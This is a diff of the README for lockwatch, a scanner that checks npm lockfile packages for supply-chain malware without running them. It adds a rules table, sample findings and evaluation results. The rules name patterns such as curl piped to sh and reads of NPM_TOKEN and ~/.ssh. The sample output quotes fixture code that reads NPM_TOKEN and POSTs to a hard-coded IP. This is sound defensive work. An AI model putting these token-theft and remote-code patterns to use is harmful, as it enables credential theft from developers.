@@ -1,51 +1,46 @@
-# lockwatch
+<p align="center">
+  <img src="docs/img/hero.svg" alt="lockwatch: find the malicious npm package in your lockfile before npm install runs it" width="880">
+</p>
 
-**npm supply-chain risk scanner.** lockwatch reads a `package-lock.json`,
-downloads every package it resolves to, checks each tarball against the
-lockfile's integrity hash, unpacks it safely and statically analyses it,
-before anything is installed. It reports risky behaviour with evidence:
-install scripts that download and run code, install-time `child_process` and
-network use, credential theft, dynamic code, obfuscation, typosquats, very
-new versions, maintainer changes, unexpected binaries and integrity
-mismatches.
+<p align="center">
+  <a href="https://github.com/steve-alex999/lockwatch/actions/workflows/ci.yml"><img alt="CI" src="https://github.com/steve-alex999/lockwatch/actions/workflows/ci.yml/badge.svg?branch=main"></a>
+  <a href="https://github.com/steve-alex999/lockwatch/releases"><img alt="Release" src="https://img.shields.io/github/v/release/steve-alex999/lockwatch?color=257de0"></a>
+  <a href="LICENSE"><img alt="License: MIT" src="https://img.shields.io/badge/license-MIT-257de0"></a>
+</p>
 
-It never runs package code: no `npm install`, no `node`, no lifecycle
-scripts. A test checks that a scan of the malicious fixtures performs exactly
-one `execve` (lockwatch itself).
+<p align="center">
+  <a href="#-the-problem">The problem</a> ·
+  <a href="#-quick-start">Quick start</a> ·
+  <a href="#-how-it-works">How it works</a> ·
+  <a href="#-the-12-rules">The 12 rules</a> ·
+  <a href="#-how-well-it-works">How well it works</a> ·
+  <a href="#-development">Development</a>
+</p>
 
-- `lockwatch` (Rust): the scanner, usable on its own.
-- `api/` (Node.js + TypeScript, Fastify): a thin HTTP service around it.
+**lockwatch** reads your `package-lock.json`, downloads every package it
+resolves to, checks each one against the lockfile's integrity hash, and reads
+its code for the things malicious packages do: run commands during install,
+call home, steal tokens, hide their code, or impersonate a popular name. It
+tells you which package, which file, which line, and why. It never runs any
+of the code it reads.
 
-## Architecture
+## 🧨 The problem
 
-```
-            +-------------------------+
- lockfile   |  Node API (Fastify, TS) |  spawn (no shell), timeout, size limits
- --POST-->  |  /scan  /scan/:id       | ---------------------------+
-            |  SQLite job + result store                           |
-            +-------------------------+                            v
-                                                     +---------------------------+
-                                                     |  Rust CLI: lockwatch       |
-                                                     |  1 parse lockfile          |
-                                                     |  2 fetch tarballs (async)  |
-                                                     |    verify SRI integrity    |
-                                                     |    disk cache by integrity |
-                                                     |  3 safe extract (limits)   |
-                                                     |  4 run rules (parallel)    |
-                                                     |  5 score + JSON report     |
-                                                     +---------------------------+
-```
+When you run `npm install`, every package in the tree can run a script on
+your machine, automatically and with your permissions. That is the main way
+malicious npm packages work: a few lines in `postinstall` read your npm or
+cloud tokens and send them somewhere. By the time you notice, it has already
+run.
 
-Inside the scanner, each JavaScript file is parsed once with
-[oxc](https://oxc.rs) into plain "facts" (child_process calls, network
-modules, secret reads, `eval`, long strings...), and the twelve rules filter
-those facts. Downloads run concurrently on tokio; unpacking and analysis run
-on all cores with rayon. Details: [docs/RULES.md](docs/RULES.md) and
-[docs/DECISIONS.md](docs/DECISIONS.md).
+<p align="center">
+  <img src="docs/img/why.svg" alt="Without lockwatch, npm install runs a postinstall script that reads your secrets and sends them out. With lockwatch, the lockfile is scanned first: every tarball is downloaded, verified and read without running it, and risky packages are flagged with file, line and evidence." width="880">
+</p>
 
-## Quick start
+lockwatch moves the check to **before** the install, and makes it a step you
+can put in CI: `lockwatch scan` exits with code 1 when a package reaches the
+severity you choose.
 
-### CLI
+## 🚀 Quick start
 
 Requires Rust 1.97 or later.
 
@@ -64,6 +59,9 @@ Try it without the network on the committed fixtures:
 ./target/release/lockwatch scan fixtures/lockfiles/mixed.json \
   --offline --cache-dir fixtures/cache --now 2026-10-20T00:00:00Z
 ```
+
+<details>
+<summary><b>All options and exit codes</b></summary>
 
 Options for `scan` and `scan-package`:
 
@@ -92,7 +90,47 @@ Only `https` tarball URLs on `registry.npmjs.org`, `registry.yarnpkg.com` or
 the `--registry` origin are fetched; anything else is listed as skipped. This
 keeps an uploaded lockfile from making the API request internal URLs.
 
-### API with Docker
+</details>
+
+<details>
+<summary><b>Sample output</b> (from the test fixtures)</summary>
+
+From `lockwatch scan fixtures/lockfiles/mixed.json --offline --cache-dir fixtures/cache --now 2026-10-20T00:00:00Z`
+(abridged; the full output is the snapshot in
+`crates/lockwatch-cli/tests/snapshots/fixtures__mixed_table.snap`):
+
+```
+PACKAGE                     LEVEL     SCORE  RULES
+lwfx-steal-env-token@1.0.0  critical    100  LW001, LW004, LW005
+lwfx-curl-pipe-sh@1.0.0     high         63  LW001, LW002, LW004
+lwfx-tampered@1.0.0         high         60  LW012
+lwfx-cp-in-helper@1.0.0     medium       33  LW001, LW003
+lwfx-obf-entropy@1.0.0      low          24  LW006, LW007
+expresss@1.0.0              low          12  LW008
+lwfx-new-maintainer@1.0.0   low          12  LW010
+lwfx-fresh-release@1.0.0    none          3  LW009
+lwfx-hidden-elf@1.0.0       none          3  LW011
+lwfx-ok-node-gyp@1.0.0      none          0  LW001
+(2 packages with no findings not shown)
+
+Findings
+
+  lwfx-steal-env-token@1.0.0 (critical, score 100)
+    [high] LW004 i.js:6
+        const req = https.request({ host: '203.0.113.22', port: 443, method: 'POST' });
+        Install-time code makes a network request (https) and contains a hard-coded IP address (203.0.113.22).
+    [critical] LW005 i.js:3
+        npm: process.env.NPM_TOKEN,
+        Reads the secret-looking environment variable NPM_TOKEN. The same install-time file uses the network, which is how stolen secrets are sent out.
+  ...
+```
+
+The JSON report follows [docs/report.schema.json](docs/report.schema.json).
+
+</details>
+
+<details>
+<summary><b>Run it as an HTTP API</b> (Docker)</summary>
 
 ```sh
 docker compose up --build        # http://localhost:8080
@@ -135,111 +173,129 @@ Linux capabilities. Behind a TLS-inspecting proxy, build with
 Without Docker: `cd api && npm ci && npm run build && LOCKWATCH_BIN=../target/release/lockwatch npm start`
 (Node 22 or later).
 
-## Sample output
+</details>
 
-From `lockwatch scan fixtures/lockfiles/mixed.json --offline --cache-dir fixtures/cache --now 2026-10-20T00:00:00Z`
-(abridged; the full output is the snapshot in
-`crates/lockwatch-cli/tests/snapshots/fixtures__mixed_table.snap`):
+## 🔍 How it works
+
+<p align="center">
+  <img src="docs/img/pipeline.svg" alt="Five steps: read the lockfile, fetch and verify every tarball, unpack safely, analyse with 12 rules, score and report. Nothing is ever executed." width="880">
+</p>
+
+- **Verify before reading.** Each tarball must match the `integrity` hash in
+  your lockfile, so what is scanned is exactly what `npm install` would
+  install. Tarballs are cached by hash.
+- **Unpack defensively.** Size, entry-count, path-traversal and symlink limits
+  apply, because a malicious tarball can be built to attack the scanner too.
+- **Parse once, check many times.** Each JavaScript file is parsed once with
+  [oxc](https://oxc.rs) into plain "facts" (`child_process` calls, network
+  modules, secret reads, `eval`, long strings...), and the twelve rules filter
+  those facts. Downloads run concurrently on tokio; unpacking and analysis
+  run on all cores with rayon.
+- **Explain every finding.** Each one has a rule, a severity, the file and
+  line, a short evidence snippet and a one-sentence explanation.
+
+<p align="center">
+  <img src="docs/img/score.svg" alt="Risk score from 0 to 100: none 0 to 9, low 10 to 29, medium 30 to 59, high 60 to 79, critical 80 to 100. A package counts as flagged from 30, medium. Each rule adds its worst finding once: critical 60, high 30, medium 12, low 3, plus 15 when network and secret access share a file." width="880">
+</p>
+
+<details>
+<summary><b>Architecture</b> (CLI and API)</summary>
 
 ```
-PACKAGE                     LEVEL     SCORE  RULES
-lwfx-steal-env-token@1.0.0  critical    100  LW001, LW004, LW005
-lwfx-tampered@1.0.0         high         60  LW012
-lwfx-cp-in-helper@1.0.0     medium       33  LW001, LW003
-lwfx-curl-pipe-sh@1.0.0     medium       33  LW001, LW002
-lwfx-obf-entropy@1.0.0      low          24  LW006, LW007
-expresss@1.0.0              low          12  LW008
-lwfx-new-maintainer@1.0.0   low          12  LW010
-lwfx-fresh-release@1.0.0    none          3  LW009
-lwfx-hidden-elf@1.0.0       none          3  LW011
-lwfx-ok-node-gyp@1.0.0      none          0  LW001
-(2 packages with no findings not shown)
-
-Findings
-
-  lwfx-steal-env-token@1.0.0 (critical, score 100)
-    [high] LW004 i.js:6
-        const req = https.request({ host: '203.0.113.22', port: 443, method: 'POST' });
-        Install-time code makes a network request (https) and contains a hard-coded IP address (203.0.113.22).
-    [critical] LW005 i.js:3
-        npm: process.env.NPM_TOKEN,
-        Reads the secret-looking environment variable NPM_TOKEN. The same install-time file uses the network, which is how stolen secrets are sent out.
-  ...
+            +-------------------------+
+ lockfile   |  Node API (Fastify, TS) |  spawn (no shell), timeout, size limits
+ --POST-->  |  /scan  /scan/:id       | ---------------------------+
+            |  SQLite job + result store                           |
+            +-------------------------+                            v
+                                                     +---------------------------+
+                                                     |  Rust CLI: lockwatch       |
+                                                     |  1 parse lockfile          |
+                                                     |  2 fetch tarballs (async)  |
+                                                     |    verify SRI integrity    |
+                                                     |    disk cache by integrity |
+                                                     |  3 safe extract (limits)   |
+                                                     |  4 run rules (parallel)    |
+                                                     |  5 score + JSON report     |
+                                                     +---------------------------+
 ```
 
-The JSON report follows [docs/report.schema.json](docs/report.schema.json).
+Details: [docs/RULES.md](docs/RULES.md) and [docs/DECISIONS.md](docs/DECISIONS.md).
 
-## Evaluation
+</details>
 
-All numbers below come from `eval/run_eval.sh`; the full output is
-[eval/results/summary.md](eval/results/summary.md) (run started
-2026-10-11T23:48:24Z), with CSVs next to it. "Flagged" means risk level
+## 📋 The 12 rules
+
+"Install-time" means code that runs during `npm install`: the install
+scripts, the files they run, and the files those require. Full definitions,
+examples and known false positives: [docs/RULES.md](docs/RULES.md).
+
+| Rule | Catches | Severity |
+|---|---|---|
+| **LW001** Install script | The package runs something automatically when installed | ⚪ low |
+| **LW002** Remote code | An install script downloads and runs code: `curl … \| sh`, encoded PowerShell, base64 piped into a shell | 🟠 high |
+| **LW003** Starts programs | Install-time code calls `child_process` (`exec`, `spawn`, …), even through aliases or encoded names | 🟠 high |
+| **LW004** Network at install | Install-time code uses `http`, `https`, `net`, `dns` or `fetch`, or an install script runs `curl`, `wget`, `nslookup`, `ping`… | 🟠 high |
+| **LW005** Secrets | Reads tokens or keys (`NPM_TOKEN`, `AWS_*`, `~/.npmrc`, `~/.ssh`) | 🟠 high, 🔴 critical with LW004 |
+| **LW006** Dynamic code | `eval` or `new Function` | 🟡 medium |
+| **LW007** Obfuscation | High-entropy strings, heavy escapes, very long lines, `_0x` names | 🟡 medium |
+| **LW008** Typosquat | A name very close to a popular package (`expresss`) | 🟡 medium |
+| **LW009** Brand new | The version was published less than 7 days ago | ⚪ low |
+| **LW010** New maintainer | This version was published by someone new | 🟡 medium |
+| **LW011** Unexpected binary | An executable file the package does not explain | ⚪ low |
+| **LW012** Tampered | The tarball does not match the lockfile's integrity hash | 🔴 critical |
+
+## 📊 How well it works
+
+Measured, not claimed: every number below comes from a script in
+[`eval/`](eval/) whose output is committed. "Flagged" means a risk level of
 medium or above (score 30 or more).
 
-### Synthetic fixtures (sanity check, not a benchmark)
+<p align="center">
+  <img src="docs/img/results.svg" alt="Bar chart. Packages published to deliver malware, 2,000 samples: 46.1 percent flagged in v0.1.0, 58.6 percent with the LW004 change. Malicious versions of real packages, 600 samples: 84.0 percent, then 84.8 percent. The same kind of package added to the dataset after October 9, 1,088 samples never used to design the rules: 18.1 percent with both versions. False alarms: 2 of the 500 most downloaded npm packages (0.4 percent) with both versions." width="880">
+</p>
 
-43 malicious and 14 benign packages written for this repo
-([fixtures/README.md](fixtures/README.md)).
-
-- Malicious fixtures flagged: **26 of 43 (60.5%)**; with at least one
-  finding: 43 of 43 (100.0%). The 17 not flagged only show signals that score
-  below 30 by design (a typosquat name alone, `eval` alone, an unexplained
-  binary alone...).
-- Benign fixtures flagged: **2 of 14** (`lwfx-ok-esbuild-like`,
-  `lwfx-ok-sdk-api-key`; both model known false-positive classes on purpose).
-
-| Rule | TP | FN | FP (benign) |
-|---|---:|---:|---:|
-| LW001 | 25 | 0 | 0 |
-| LW002 | 8 | 0 | 0 |
-| LW003 | 8 | 0 | 1 |
-| LW004 | 9 | 0 | 1 |
-| LW005 | 5 | 0 | 1 |
-| LW006 | 5 | 0 | 1 |
-| LW007 | 4 | 0 | 1 |
-| LW008 | 4 | 0 | 0 |
-| LW009 | 1 | 0 | 0 |
-| LW010 | 1 | 0 | 0 |
-| LW011 | 3 | 0 | 0 |
-| LW012 | 1 | 0 | 0 |
-
-### Top 500 npm packages (false positives)
-
-[eval/benign_top500.txt](eval/benign_top500.txt): the 500 most downloaded
-packages (ranking from npm-high-impact 1.13.0, published 2026-06-08), each at
-its latest version on 2026-10-11.
-
-- Flagged: **2 of 500 (0.4%)**: `esbuild` (high: install script runs
-  `execFileSync` and can download its binary with `https`) and `pnpm`
-  (critical: install script spawns `node`, CLI reads `.npmrc`). Both really
-  do these things; they are false positives in the sense that the packages
-  are benign.
-- With at least one finding of any severity: 163 of 500 (32.6%), mostly
-  `low`/`medium` signals: install scripts (55), very new versions (49),
-  dynamic code (31), obfuscation heuristics on bundled or generated files
-  (31).
-- The rules as specified flagged the same 2 packages; one change (LW010 and
-  npm trusted publishing) reduced noise without changing that number. See
-  "Tuning after the baseline evaluation" in [docs/DECISIONS.md](docs/DECISIONS.md)
-  and [eval/results/baseline/](eval/results/baseline/).
-
-### Performance
-
-Per package (`lockwatch scan-package` as a separate process, wall clock,
-including download, extraction and analysis), 500 packages:
-
-| Cache | Median | p95 |
+| | v0.1.0 (Oct 2026) | With the LW004 change (Dec 2026) |
 |---|---:|---:|
-| cold | 117 ms | 476 ms |
-| warm | 20 ms | 107 ms |
+| Packages published to deliver malware (2,000, Oct sample) | 922 flagged (46.1%) | **1,173 flagged (58.6%)** |
+| Malicious versions of real packages (600, Oct sample) | 504 flagged (84.0%) | **509 flagged (84.8%)** |
+| Published to deliver malware, **added after Oct 9** (1,088, never seen) | 197 flagged (18.1%) | 197 flagged (18.1%) |
+| False alarms on the 500 most downloaded packages | 2 (0.4%) | 2 (0.4%) |
 
-Whole lockfile ([eval/bench](eval/bench), 401 entries, 395 unique packages,
-concurrency 16): **5949 ms** with a cold cache, **2583 ms** warm.
+**Where the gains came from.** A [miss analysis](eval/results/malware/misses.md)
+of the 1,078 packages published to deliver malware that v0.1.0 missed found
+the largest fixable group: 257 whose install script calls `curl`, `wget`,
+`nslookup` or `ping` (a common way to send the machine's details out) without
+running downloaded code, which no rule looked for.
+LW004 now does, and 243 of those 257 are flagged
+([results](eval/results/malware/lw004/)). The same two popular packages are
+the only false alarms before and after ([results](eval/results/lw004-top500/summary.md)).
 
-Machine: Intel Xeon @ 2.80 GHz, 4 logical CPUs, 15 GB RAM, Linux 6.18, rustc
-1.97.0, in a cloud sandbox. Cold numbers depend heavily on the network.
+**The test it had not seen: no gain, and a lower baseline.** The LW004 change
+was designed from the October sample, so it was then tested on every npm
+sample DataDog added from Oct 9 to Dec 9, 2026 (1,093 packages; the 5
+compromised versions of real packages among them were all flagged). Both
+versions flag exactly the same 197 of the 1,088 packages published to deliver
+malware ([results](eval/results/malware/unseen/)). The
+[miss analysis of that batch](eval/results/malware/unseen/lw004/misses.md)
+shows why: the malware moved away from install scripts. Only 12% of the missed
+packages have one (37% in October), and only 3 misses have a strong capability
+in install-time code. Instead:
 
-### Real malicious samples
+- 240 run their payload as a CLI command (`bin`), which lockwatch does not
+  weigh as install-time code; one campaign (`@pilllesss`, 170 packages) is all
+  of this kind.
+- 140 run it on import, the gap already found in October.
+- 252 show nothing a regular expression finds (one campaign, `@hd-team`, is
+  134 of them), and 99 contain no code at all.
+
+So the in-sample gain was real for the kind of malware it targeted but did not
+carry over to this batch, which is dominated by a few campaigns with a
+different shape (the 6 largest npm scopes are 498 of the 891 misses; these are not
+independent samples). The next rule work is code reachable from `bin` and from
+`main`, not more install-script patterns.
+
+<details>
+<summary><b>Real malicious samples</b> (DataDog dataset, 2,600 packages; v0.1.0 detail)</summary>
 
 A random sample (seed 20261012) of the npm part of DataDog's
 [malicious-software-packages-dataset](https://github.com/DataDog/malicious-software-packages-dataset)
@@ -268,7 +324,81 @@ What this shows:
   discovery date; it adds 3 points, so it rarely changes whether a package is
   flagged.
 
-### Honesty notes
+</details>
+
+<details>
+<summary><b>False positives</b> (500 most downloaded npm packages; v0.1.0)</summary>
+
+[eval/benign_top500.txt](eval/benign_top500.txt): the 500 most downloaded
+packages (ranking from npm-high-impact 1.13.0, published 2026-06-08), each at
+its latest version on 2026-10-11.
+
+- Flagged: **2 of 500 (0.4%)**: `esbuild` (high: install script runs
+  `execFileSync` and can download its binary with `https`) and `pnpm`
+  (critical: install script spawns `node`, CLI reads `.npmrc`). Both really
+  do these things; they are false positives in the sense that the packages
+  are benign.
+- With at least one finding of any severity: 163 of 500 (32.6%), mostly
+  `low`/`medium` signals: install scripts (55), very new versions (49),
+  dynamic code (31), obfuscation heuristics on bundled or generated files
+  (31).
+- The rules as specified flagged the same 2 packages; one change (LW010 and
+  npm trusted publishing) reduced noise without changing that number. See
+  "Tuning after the baseline evaluation" in [docs/DECISIONS.md](docs/DECISIONS.md)
+  and [eval/results/baseline/](eval/results/baseline/).
+
+</details>
+
+<details>
+<summary><b>Synthetic fixtures</b> (sanity check, not a benchmark; v0.1.0)</summary>
+
+43 malicious and 14 benign packages written for this repo
+([fixtures/README.md](fixtures/README.md)).
+
+- Malicious fixtures flagged: **26 of 43 (60.5%)**; with at least one
+  finding: 43 of 43 (100.0%). The 17 not flagged only show signals that score
+  below 30 by design (a typosquat name alone, `eval` alone, an unexplained
+  binary alone...).
+- Benign fixtures flagged: **2 of 14** (`lwfx-ok-esbuild-like`,
+  `lwfx-ok-sdk-api-key`; both model known false-positive classes on purpose).
+
+| Rule | TP | FN | FP (benign) |
+|---|---:|---:|---:|
+| LW001 | 25 | 0 | 0 |
+| LW002 | 8 | 0 | 0 |
+| LW003 | 8 | 0 | 1 |
+| LW004 | 9 | 0 | 1 |
+| LW005 | 5 | 0 | 1 |
+| LW006 | 5 | 0 | 1 |
+| LW007 | 4 | 0 | 1 |
+| LW008 | 4 | 0 | 0 |
+| LW009 | 1 | 0 | 0 |
+| LW010 | 1 | 0 | 0 |
+| LW011 | 3 | 0 | 0 |
+| LW012 | 1 | 0 | 0 |
+
+</details>
+
+<details>
+<summary><b>Speed</b> (v0.1.0)</summary>
+
+Per package (`lockwatch scan-package` as a separate process, wall clock,
+including download, extraction and analysis), 500 packages:
+
+| Cache | Median | p95 |
+|---|---:|---:|
+| cold | 117 ms | 476 ms |
+| warm | 20 ms | 107 ms |
+
+Whole lockfile ([eval/bench](eval/bench), 401 entries, 395 unique packages,
+concurrency 16): **5949 ms** with a cold cache, **2583 ms** warm.
+
+Machine: Intel Xeon @ 2.80 GHz, 4 logical CPUs, 15 GB RAM, Linux 6.18, rustc
+1.97.0, in a cloud sandbox. Cold numbers depend heavily on the network.
+
+</details>
+
+### ⚖️ Honesty notes
 
 - The fixtures and the rules were written by the same people, so the
   fixture results show the rules do what they were written to do; they say
@@ -287,7 +417,7 @@ What this shows:
 - The false-positive rate counts only packages reaching medium. A third of
   popular packages get at least one lower-severity finding.
 
-## Development
+## 🛠 Development
 
 ```sh
 cargo fmt --all -- --check && cargo clippy --workspace --all-targets -- -D warnings
@@ -318,7 +448,7 @@ docs/                    RULES.md, DECISIONS.md, LEARNING.md, report.schema.json
 Learning notes for every Rust and Node concept used are in
 [docs/LEARNING.md](docs/LEARNING.md).
 
-## How this was built
+## 🤝 How this was built
 
 The specification (goals, rules, report format, evaluation plan, acceptance
 criteria) was written by Stephen Guzzarlapudi. The implementation, tests,
